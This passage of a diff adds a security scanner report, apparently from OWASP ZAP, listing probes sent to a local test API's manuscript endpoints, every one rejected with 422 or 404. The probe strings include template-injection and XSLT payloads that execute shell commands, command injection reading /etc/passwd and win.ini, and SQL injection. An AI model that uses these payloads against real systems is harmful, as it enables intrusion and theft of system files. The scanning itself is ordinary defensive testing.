+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "65",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "55",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "67",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "953",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj 6307*3619 zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1009",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj#set($x=8719*7359)${x}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "976",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj#{4870*3107}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "968",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj${2861*3115}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1001",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj<%=8268*7066%>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1014",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj<p th:text=\\\"${6459*4107}\\\"><\/p>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "979",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{#7972*4334}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "960",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{5119*5831}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "983",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{@3035*6817}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1016",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{@math key=\\\"1359\\\" method=\\\"multiply\\\" operand=\\\"8195\\\"\/}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "990",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{{6621*8031}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1019",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{{91700|add:82520}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "998",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{{=7053*8826}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1025",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"zj{{print \\\"4650\\\" \\\"2953\\\"}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1189",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"{system(\\\"sleep 15\\\")}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1142",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1164",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1176",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1157",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/ ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "12",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id/file",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id\/file ()(multipart:file)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1304",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id/file/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id\/file\/ ()(multipart:file)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "2",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id ()({title,description,members:[{}],units:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1315",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/ ()({title,description,members:[{}],units:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1140",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"#set($engine=\\\"\\\")\\n#set($proc=$engine.getClass().forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"sleep 15\\\"))\\n#set($null=$proc.waitFor())\\n${null}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1183",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"#{%x(sleep 15)}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1151",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"#{global.process.mainModule.require('child_process').execSync('sleep 15').toString()}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "587",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "594",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}\\\\\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1165",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"${__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "310",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "337",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"'(\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "583",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"';print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var='\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "606",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"+response.write({0}*{1})+\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "151",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"3961648764233203994.owasp.org\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "161",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"5;URL='https:\/\/3961648764233203994.owasp.org'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "175",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"5;URL='https:\/\/3961648764233203994.owasp.org\/?John Doe'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "327",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\";\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "595",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "914",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<!--\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "273",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<!--#EXEC cmd=\\\"dir \\\\\\\"-->\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "261",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<!--#EXEC cmd=\\\"ls \/\\\"-->\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1496",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1135",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<#assign ex=\\\"freemarker.template.utility.Execute\\\"?new()> ${ ex(\\\"sleep 15\\\") }\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1146",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<%= global.process.mainModule.require('child_process').execSync('sleep 15').toString()%>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1177",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<%=%x(sleep 15)%>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1521",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<xsl:value-of select=\\\"document('http:\/\/naive-api:22')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1530",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<xsl:value-of select=\\\"php:function('exec','erroneous_command 2>\u0026amp;1')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1500",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1516",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "1526",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"<xsl:variable name=\\\"rtobject\\\" select=\\\"runtime:getRuntime()\\\"\/>\\n<xsl:variable name=\\\"process\\\" select=\\\"runtime:exec($rtobject,'erroneous_command')\\\"\/>\\n<xsl:variable name=\\\"waiting\\\" select=\\\"process:waitFor($process)\\\"\/>\\n<xsl:value-of select=\\\"$process\\\"\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "356",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe AND 1=1 -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "361",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe AND 1=2 -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "367",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe OR 1=1 -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "388",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "9",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "683",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe\u0026cat \/etc\/passwd\u0026\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "718",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe\u0026type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "371",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe' AND '1'='1' -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "377",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe' AND '1'='2' -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "383",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe' OR '1'='1' -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "395",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe' UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "315",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "702",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe'\u0026cat \/etc\/passwd\u0026'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "737",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe'\u0026type %SYSTEMROOT%\\\\win.ini\u0026'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "341",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe'(\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "407",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe') UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "707",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe';cat \/etc\/passwd;'\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "756",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe';get-help\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "741",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe'|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
+							"otherinfo": ""
+						},
+						{
+							"id": "402",
+							"uri": "http://naive-api:8000/api/v1/projects/project_id/artifacts/manuscripts/artifact_id",
+							"nodeName": "http:\/\/naive-api:8000\/api\/v1\/projects\/project_id\/artifacts\/manuscripts\/artifact_id ()(\"John Doe) UNION ALL select NULL -- \")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "422",
